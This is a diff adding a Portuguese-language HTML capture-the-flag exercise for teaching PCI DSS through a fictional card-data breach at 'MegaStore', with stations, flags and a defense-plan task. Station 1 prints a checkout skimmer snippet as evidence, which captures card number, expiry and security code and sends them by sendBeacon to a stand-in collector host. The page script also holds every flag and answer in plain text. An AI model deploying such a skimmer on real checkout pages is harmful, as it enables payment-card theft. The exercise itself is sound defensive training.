@@ -1,0 +1,769 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Breach at MegaStore — PCI Incident Hunt</title>
+  <style>
+    :root {
+      --bg: #07111f;
+      --panel: #0d1b2a;
+      --panel-2: #10243a;
+      --border: #26445f;
+      --text: #e8f1fa;
+      --muted: #9fb3c8;
+      --cyan: #38d9e6;
+      --green: #52d273;
+      --yellow: #ffd166;
+      --red: #ff6b6b;
+      --mono: "Courier New", Courier, monospace;
+      --sans: Arial, Helvetica, sans-serif;
+    }
+
+    * {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      background: var(--bg);
+      color: var(--text);
+      font-family: var(--sans);
+      line-height: 1.5;
+    }
+
+    header {
+      border-bottom: 1px solid var(--border);
+      background: #081726;
+      padding: 24px;
+    }
+
+    .header-content,
+    main {
+      width: min(1100px, calc(100% - 32px));
+      margin: 0 auto;
+    }
+
+    .eyebrow {
+      color: var(--cyan);
+      font-family: var(--mono);
+      font-size: 0.85rem;
+      letter-spacing: 0.08em;
+      text-transform: uppercase;
+      margin: 0 0 8px;
+    }
+
+    h1,
+    h2,
+    h3 {
+      margin-top: 0;
+    }
+
+    h1 {
+      font-size: clamp(1.8rem, 4vw, 2.7rem);
+      margin-bottom: 8px;
+    }
+
+    .subtitle {
+      color: var(--muted);
+      margin: 0;
+      max-width: 800px;
+    }
+
+    .status-bar {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 12px;
+      margin-top: 18px;
+    }
+
+    .status-item {
+      background: var(--panel);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 8px 12px;
+      font-family: var(--mono);
+      font-size: 0.9rem;
+    }
+
+    main {
+      padding: 28px 0 48px;
+    }
+
+    .alert,
+    .mission-card,
+    .station,
+    .final-card {
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      background: var(--panel);
+      padding: 22px;
+      margin-bottom: 20px;
+    }
+
+    .alert {
+      border-left: 5px solid var(--yellow);
+      background: #1d1a10;
+    }
+
+    .alert strong {
+      color: var(--yellow);
+    }
+
+    .mission-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(230px, 1fr));
+      gap: 14px;
+      margin-top: 16px;
+    }
+
+    .role-card {
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      background: var(--panel-2);
+      padding: 14px;
+    }
+
+    .role-card h3 {
+      color: var(--cyan);
+      font-size: 1rem;
+      margin-bottom: 6px;
+    }
+
+    .station {
+      opacity: 0.55;
+      position: relative;
+    }
+
+    .station.unlocked {
+      opacity: 1;
+    }
+
+    .station.locked::after {
+      content: "🔒 Estação bloqueada — capture a flag anterior para desbloquear.";
+      display: block;
+      margin-top: 16px;
+      color: var(--muted);
+      font-size: 0.92rem;
+      font-family: var(--mono);
+    }
+
+    .station-header {
+      display: flex;
+      align-items: flex-start;
+      justify-content: space-between;
+      gap: 16px;
+      border-bottom: 1px solid var(--border);
+      padding-bottom: 12px;
+      margin-bottom: 18px;
+    }
+
+    .station-number {
+      color: var(--cyan);
+      font-family: var(--mono);
+      font-size: 0.9rem;
+      text-transform: uppercase;
+    }
+
+    .points {
+      white-space: nowrap;
+      background: #133524;
+      border: 1px solid #2f7049;
+      border-radius: 999px;
+      color: var(--green);
+      font-family: var(--mono);
+      font-size: 0.85rem;
+      padding: 5px 10px;
+    }
+
+    .evidence {
+      background: #050b12;
+      border: 1px solid #1e3a52;
+      border-radius: 8px;
+      padding: 14px;
+      overflow-x: auto;
+      margin: 16px 0;
+    }
+
+    pre {
+      margin: 0;
+      color: #c9e7ff;
+      font-family: var(--mono);
+      font-size: 0.86rem;
+      white-space: pre-wrap;
+    }
+
+    .question {
+      margin: 20px 0;
+      padding-top: 4px;
+    }
+
+    label {
+      display: block;
+      margin: 9px 0;
+      cursor: pointer;
+    }
+
+    input[type="radio"],
+    input[type="checkbox"] {
+      accent-color: var(--cyan);
+      margin-right: 8px;
+    }
+
+    input[type="text"],
+    textarea {
+      width: 100%;
+      background: #06111d;
+      border: 1px solid var(--border);
+      border-radius: 7px;
+      color: var(--text);
+      font-family: var(--mono);
+      font-size: 0.95rem;
+      padding: 11px;
+    }
+
+    textarea {
+      min-height: 150px;
+      resize: vertical;
+    }
+
+    button {
+      border: 1px solid var(--cyan);
+      border-radius: 7px;
+      background: #093041;
+      color: var(--text);
+      cursor: pointer;
+      font-weight: bold;
+      padding: 10px 14px;
+      transition: 0.2s ease;
+    }
+
+    button:hover {
+      background: #0d4a62;
+    }
+
+    button.secondary {
+      border-color: var(--yellow);
+      background: #392d0d;
+      margin-top: 8px;
+    }
+
+    .feedback {
+      display: none;
+      border-radius: 7px;
+      margin-top: 14px;
+      padding: 12px;
+    }
+
+    .feedback.success {
+      display: block;
+      background: #133524;
+      border: 1px solid #2f7049;
+      color: #bff5cb;
+    }
+
+    .feedback.error {
+      display: block;
+      background: #391719;
+      border: 1px solid #803438;
+      color: #ffd1d1;
+    }
+
+    .hint {
+      display: none;
+      color: #ffe8a7;
+      background: #31270e;
+      border: 1px solid #725b17;
+      border-radius: 7px;
+      margin-top: 12px;
+      padding: 12px;
+    }
+
+    .hint.visible {
+      display: block;
+    }
+
+    .completed {
+      border-color: var(--green);
+    }
+
+    .completed .station-header h2::after {
+      content: " ✓";
+      color: var(--green);
+    }
+
+    .final-card {
+      display: none;
+      border-color: var(--green);
+    }
+
+    .final-card.visible {
+      display: block;
+    }
+
+    .control-list {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+      gap: 4px 18px;
+      margin: 14px 0;
+    }
+
+    .certificate {
+      display: none;
+      margin-top: 20px;
+      padding: 22px;
+      background: #102b20;
+      border: 1px solid #3a8953;
+      border-radius: 10px;
+    }
+
+    .certificate.visible {
+      display: block;
+    }
+
+    .certificate h2 {
+      color: var(--green);
+      margin-bottom: 8px;
+    }
+
+    .small {
+      color: var(--muted);
+      font-size: 0.9rem;
+    }
+
+    .danger {
+      color: var(--red);
+    }
+
+    @media (max-width: 600px) {
+      .station-header {
+        flex-direction: column;
+      }
+    }
+  </style>
+</head>
+<body>
+  <header>
+    <div class="header-content">
+      <p class="eyebrow">ADA Tech · Frameworks de Segurança · Simulação educacional</p>
+      <h1>Breach at MegaStore</h1>
+      <p class="subtitle">
+        Investigue uma exposição fictícia de dados de pagamento, capture flags,
+        entenda o fluxo de cartões e proponha controles alinhados ao PCI DSS.
+      </p>
+
+      <div class="status-bar">
+        <div class="status-item">STATUS: <span class="danger">INCIDENTE ATIVO</span></div>
+        <div class="status-item">PONTOS: <span id="score">0</span>/40</div>
+        <div class="status-item">FLAGS: <span id="flags">0</span>/4</div>
+      </div>
+    </div>
+  </header>
+
+  <main>
+    <section class="alert">
+      <strong>Briefing da missão:</strong>
+      A adquirente da MegaStore alertou sobre possíveis indícios de fraude associados
+      a compras recentes. Sua equipe deve analisar evidências fictícias, identificar
+      riscos, capturar flags e propor uma resposta inicial. Nenhum dado apresentado
+      nesta atividade é real.
+    </section>
+
+    <section class="mission-card">
+      <h2>Como jogar</h2>
+      <ol>
+        <li>Trabalhem em grupo e discutam antes de responder.</li>
+        <li>Leiam a evidência de cada estação.</li>
+        <li>Respondam à pergunta e submetam a flag correta.</li>
+        <li>Uma estação é desbloqueada somente após a anterior ser concluída.</li>
+        <li>Ao final, priorizem controles e evidências de PCI DSS.</li>
+      </ol>
+
+      <div class="mission-grid">
+        <article class="role-card">
+          <h3>🔍 Investigador/a</h3>
+          <p>Busca pistas, comportamentos suspeitos e exposição de dados.</p>
+        </article>
+        <article class="role-card">
+          <h3>🗺️ Mapeador/a</h3>
+          <p>Relaciona cada falha ao fluxo Cliente → Lojista → Gateway → Emissor.</p>
+        </article>
+        <article class="role-card">
+          <h3>🛡️ Analista PCI</h3>
+          <p>Conecta risco, controle e evidência que provaria sua aplicação.</p>
+        </article>
+        <article class="role-card">
+          <h3>📣 Porta-voz</h3>
+          <p>Registra a decisão final e apresenta a estratégia do grupo.</p>
+        </article>
+      </div>
+    </section>
+
+    <section class="station unlocked" id="station1">
+      <div class="station-header">
+        <div>
+          <p class="station-number">Estação 01</p>
+          <h2>Checkout comprometido</h2>
+        </div>
+        <span class="points">10 pontos</span>
+      </div>
+
+      <p>
+        O time encontrou um script externo carregado na página de pagamento.
+        Analise o artefato e descubra em qual ponto os dados podem ter sido expostos.
+      </p>
+
+      <div class="evidence">
+        <pre>&lt;form id="payment-form"&gt;
+  &lt;input id="cardholder-name" placeholder="Nome no cartão"&gt;
+  &lt;input id="payment-number" placeholder="Número do cartão"&gt;
+  &lt;input id="expiry" placeholder="MM/AA"&gt;
+  &lt;input id="security-code" placeholder="Código de segurança"&gt;
+  &lt;button type="submit"&gt;Pagar&lt;/button&gt;
+&lt;/form&gt;
+
+&lt;script src="https://cdn.megastore.exemplo/checkout.js"&gt;&lt;/script&gt;
+&lt;script src="https://analytics-live.exemplo/sdk.js"&gt;&lt;/script&gt;</pre>
+      </div>
+
+      <div class="evidence">
+        <pre>// Trecho de sdk.js
+document.getElementById("payment-form").addEventListener("submit", () => {
+  const checkoutData = {
+    payment: document.getElementById("payment-number").value,
+    expiry: document.getElementById("expiry").value,
+    securityCode: document.getElementById("security-code").value
+  };
+
+  navigator.sendBeacon(
+    "https://external-collector.exemplo/collect",
+    JSON.stringify(checkoutData)
+  );
+});</pre>
+      </div>
+
+      <div class="question">
+        <strong>Onde ocorreu a possível captura dos dados?</strong>
+        <label><input type="radio" name="s1" value="a"> No banco emissor, após a autorização.</label>
+        <label><input type="radio" name="s1" value="b"> No checkout da MegaStore, antes do envio legítimo ao gateway.</label>
+        <label><input type="radio" name="s1" value="c"> Na bandeira, durante o roteamento.</label>
+      </div>
+
+      <div class="question">
+        <label for="flag1"><strong>Capture a flag da estação:</strong></label>
+        <input id="flag1" type="text" placeholder="FLAG{...}" autocomplete="off" />
+      </div>
+
+      <button onclick="validateStation(1)">Validar evidência</button>
+      <button class="secondary" onclick="toggleHint(1)">Solicitar pista</button>
+
+      <div class="hint" id="hint1">
+        Pista: observe o evento monitorado pelo script. Ele lê os campos antes ou depois
+        que o formulário é enviado ao provedor de pagamento?
+      </div>
+
+      <div class="feedback" id="feedback1"></div>
+    </section>
+
+    <section class="station locked" id="station2">
+      <div class="station-header">
+        <div>
+          <p class="station-number">Estação 02</p>
+          <h2>Dados perigosos nos logs</h2>
+        </div>
+        <span class="points">10 pontos</span>
+      </div>
+
+      <p>
+        Após a análise do checkout, a equipe encontrou registros técnicos de uma
+        transação. Identifique o dado que representa a violação mais crítica.
+      </p>
+
+      <div class="evidence">
+        <pre>[DEBUG] Payment request received
+order_id=MS-48291
+payment_token=tok_demo_48291
+masked_pan=4111-XXXX-XXXX-1111
+security_code=123
+status=APPROVED
+
+[INFO] Payment authorization completed
+authorization_id=AUTH-DEMO-9921</pre>
+      </div>
+
+      <div class="question">
+        <strong>Qual dado não pode ser armazenado após a autorização?</strong>
+        <label><input type="radio" name="s2" value="a"> Identificador do pedido.</label>
+        <label><input type="radio" name="s2" value="b"> Token de pagamento.</label>
+        <label><input type="radio" name="s2" value="c"> Código de segurança do cartão.</label>
+        <label><input type="radio" name="s2" value="d"> Código de autorização.</label>
+      </div>
+
+      <div class="question">
+        <label for="flag2"><strong>Capture a flag da estação:</strong></label>
+        <input id="flag2" type="text" placeholder="FLAG{...}" autocomplete="off" />
+      </div>
+
+      <button onclick="validateStation(2)">Validar evidência</button>
+      <button class="secondary" onclick="toggleHint(2)">Solicitar pista</button>
+
+      <div class="hint" id="hint2">
+        Pista: pense na diferença entre dados do titular do cartão e dados de autenticação
+        sensíveis. Qual deles nunca deve permanecer após a autorização?
+      </div>
+
+      <div class="feedback" id="feedback2"></div>
+    </section>
+
+    <section class="station locked" id="station3">
+      <div class="station-header">
+        <div>
+          <p class="station-number">Estação 03</p>
+          <h2>Rede sem fronteiras</h2>
+        </div>
+        <span class="points">10 pontos</span>
+      </div>
+
+      <p>
+        A investigação mostrou que um fornecedor externo conseguiu alcançar um sistema
+        ligado ao ambiente de pagamento a partir de uma rede não confiável.
+      </p>
+
+      <div class="evidence">
+        <pre>TOPOLOGIA SIMPLIFICADA
+
+Wi-Fi Visitantes / Fornecedores
+            |
+            v
+Rede Corporativa ------------------> Banco ligado ao CDE
+                                      (ambiente de pagamento)
+
+Regra observada:
+ALLOW origem=rede_visitantes destino=banco_cde porta=3306</pre>
+      </div>
+
+      <div class="question">
+        <strong>Qual é a falha principal?</strong>
+        <label><input type="radio" name="s3" value="a"> Falta de segmentação entre rede não confiável e ambiente de pagamento.</label>
+        <label><input type="radio" name="s3" value="b"> O emissor recusou a compra.</label>
+        <label><input type="radio" name="s3" value="c"> O cliente errou o código de segurança.</label>
+      </div>
+
+      <div class="question">
+        <label for="flag3"><strong>Capture a flag da estação:</strong></label>
+        <input id="flag3" type="text" placeholder="FLAG{...}" autocomplete="off" />
+      </div>
+
+      <button onclick="validateStation(3)">Validar evidência</button>
+      <button class="secondary" onclick="toggleHint(3)">Solicitar pista</button>
+
+      <div class="hint" id="hint3">
+        Pista: o CDE não deve ser acessível por uma rede de visitantes. Que barreira
+        deveria separar esses ambientes?
+      </div>
+
+      <div class="feedback" id="feedback3"></div>
+    </section>
+
+    <section class="station locked" id="station4">
+      <div class="station-header">
+        <div>
+          <p class="station-number">Estação 04</p>
+          <h2>Contenção e evidências</h2>
+        </div>
+        <span class="points">10 pontos</span>
+      </div>
+
+      <p>
+        A equipe confirmou uma possível exposição. Agora, a prioridade é conter o risco
+        sem destruir evidências necessárias para a investigação e auditoria.
+      </p>
+
+      <div class="question">
+        <strong>Qual ação deve ocorrer primeiro?</strong>
+        <label><input type="radio" name="s4" value="a"> Apagar os logs para evitar que mais pessoas os vejam.</label>
+        <label><input type="radio" name="s4" value="b"> Ignorar o alerta até ter certeza absoluta de todos os detalhes.</label>
+        <label><input type="radio" name="s4" value="c"> Conter a ameaça, preservar evidências e acionar a resposta a incidentes.</label>
+      </div>
+
+      <div class="question">
+        <label for="flag4"><strong>Capture a flag final:</strong></label>
+        <input id="flag4" type="text" placeholder="FLAG{...}" autocomplete="off" />
+      </div>
+
+      <button onclick="validateStation(4)">Finalizar investigação</button>
+      <button class="secondary" onclick="toggleHint(4)">Solicitar pista</button>
+
+      <div class="hint" id="hint4">
+        Pista: em um incidente, apagar evidências prejudica a análise. A primeira etapa
+        combina redução do impacto com preservação de informações.
+      </div>
+
+      <div class="feedback" id="feedback4"></div>
+    </section>
+
+    <section class="final-card" id="finalCard">
+      <p class="eyebrow">Missão complementar</p>
+      <h2>Plano de defesa da MegaStore</h2>
+      <p>
+        Escolham <strong>três controles prioritários</strong>. Depois, descrevam qual
+        risco cada controle reduz, em que ponto do fluxo ele atua e qual evidência
+        demonstraria seu funcionamento.
+      </p>
+
+      <div class="control-list">
+        <label><input type="checkbox" name="controls"> Tokenização ou campos hospedados pelo provedor</label>
+        <label><input type="checkbox" name="controls"> MFA para acessos administrativos</label>
+        <label><input type="checkbox" name="controls"> Contas individuais e revisão de acessos</label>
+        <label><input type="checkbox" name="controls"> Inventário e aprovação de scripts</label>
+        <label><input type="checkbox" name="controls"> Monitoramento de integridade do checkout</label>
+        <label><input type="checkbox" name="controls"> Segmentação de rede</label>
+        <label><input type="checkbox" name="controls"> Mascaramento e proteção de logs</label>
+        <label><input type="checkbox" name="controls"> Gestão de acesso de fornecedores</label>
+        <label><input type="checkbox" name="controls"> Cofre e rotação de segredos</label>
+        <label><input type="checkbox" name="controls"> Processo de resposta a incidentes</label>
+      </div>
+
+      <label for="defensePlan"><strong>Justificativa do grupo:</strong></label>
+      <textarea id="defensePlan" placeholder="Controle 1 → risco reduzido → ponto do fluxo → evidência.
+Controle 2 → risco reduzido → ponto do fluxo → evidência.
+Controle 3 → risco reduzido → ponto do fluxo → evidência."></textarea>
+
+      <button onclick="submitFinalPlan()">Registrar plano de defesa</button>
+      <div class="feedback" id="finalFeedback"></div>
+
+      <div class="certificate" id="certificate">
+        <h2>✓ Missão concluída</h2>
+        <p>
+          Sua equipe concluiu a investigação da MegaStore com
+          <strong><span id="finalScore">40</span>/40 pontos</strong>.
+        </p>
+        <p>
+          Lembrete-chave: <strong>tokenização pode reduzir exposição e escopo, mas não
+          elimina automaticamente os riscos do checkout ou as responsabilidades de segurança.</strong>
+        </p>
+        <p class="small">
+          Próximo passo em sala: apresentem, em 60 segundos, a principal falha encontrada,
+          o controle prioritário e a evidência que um auditor deveria solicitar.
+        </p>
+      </div>
+    </section>
+  </main>
+
+  <script>
+    const stations = {
+      1: {
+        answer: "b",
+        flag: "FLAG{CHECKOUT_SKIMMING_DETECTED}",
+        success: "Flag capturada. O script externo lê os campos do checkout antes do envio ao fluxo legítimo de pagamento."
+      },
+      2: {
+        answer: "c",
+        flag: "FLAG{SAD_FOUND_IN_LOGS}",
+        success: "Flag capturada. O código de segurança é dado de autenticação sensível e não deve ser retido após a autorização."
+      },
+      3: {
+        answer: "a",
+        flag: "FLAG{CDE_NETWORK_BOUNDARY_FAILED}",
+        success: "Flag capturada. Uma rede de visitantes ou fornecedores não deve alcançar diretamente componentes ligados ao CDE."
+      },
+      4: {
+        answer: "c",
+        flag: "FLAG{CONTAINMENT_AND_EVIDENCE_FIRST}",
+        success: "Flag capturada. Ameaça contida e evidências preservadas: investigação concluída."
+      }
+    };
+
+    let score = 0;
+    let completedFlags = 0;
+
+    function normalize(value) {
+      return value.trim().toUpperCase();
+    }
+
+    function validateStation(number) {
+      const config = stations[number];
+      const selected = document.querySelector(`input[name="s${number}"]:checked`);
+      const flagInput = document.getElementById(`flag${number}`);
+      const feedback = document.getElementById(`feedback${number}`);
+      const station = document.getElementById(`station${number}`);
+
+      if (station.classList.contains("completed")) {
+        return;
+      }
+
+      if (!selected) {
+        showFeedback(feedback, "error", "Escolham uma resposta antes de validar.");
+        return;
+      }
+
+      if (selected.value !== config.answer) {
+        showFeedback(feedback, "error", "Resposta incorreta. Releiam a evidência e usem a pista, se necessário.");
+        return;
+      }
+
+      if (normalize(flagInput.value) !== config.flag) {
+        showFeedback(feedback, "error", "A análise está no caminho certo, mas a flag não foi aceita. Confiram a estrutura: FLAG{...}");
+        return;
+      }
+
+      station.classList.add("completed");
+      showFeedback(feedback, "success", config.success);
+
+      score += 10;
+      completedFlags += 1;
+      document.getElementById("score").textContent = score;
+      document.getElementById("flags").textContent = completedFlags;
+
+      if (number < 4) {
+        const nextStation = document.getElementById(`station${number + 1}`);
+        nextStation.classList.remove("locked");
+        nextStation.classList.add("unlocked");
+        nextStation.scrollIntoView({ behavior: "smooth", block: "start" });
+      } else {
+        document.getElementById("finalCard").classList.add("visible");
+        document.getElementById("finalCard").scrollIntoView({ behavior: "smooth", block: "start" });
+      }
+    }
+
+    function toggleHint(number) {
+      document.getElementById(`hint${number}`).classList.toggle("visible");
+    }
+
+    function showFeedback(element, type, message) {
+      element.className = `feedback ${type}`;
+      element.textContent = message;
+    }
+
+    function submitFinalPlan() {
+      const selectedControls = document.querySelectorAll('input[name="controls"]:checked');
+      const plan = document.getElementById("defensePlan").value.trim();
+      const feedback = document.getElementById("finalFeedback");
+
+      if (selectedControls.length !== 3) {
+        showFeedback(feedback, "error", "Escolham exatamente três controles prioritários.");
+        return;
+      }
+
+      if (plan.length < 120) {
+        showFeedback(
+          feedback,
+          "error",
+          "Detalhem melhor o plano. Explique risco, ponto do fluxo e evidência para cada controle."
+        );
+        return;
+      }
+
+      showFeedback(
+        feedback,
+        "success",
+        "Plano registrado. Preparem uma apresentação de 60 segundos para defender as prioridades escolhidas."
+      );
+
+      document.getElementById("finalScore").textContent = score;
+      document.getElementById("certificate").classList.add("visible");
+      document.getElementById("certificate").scrollIntoView({ behavior: "smooth", block: "start" });
+    }
+  </script>
+</body>
+</html>
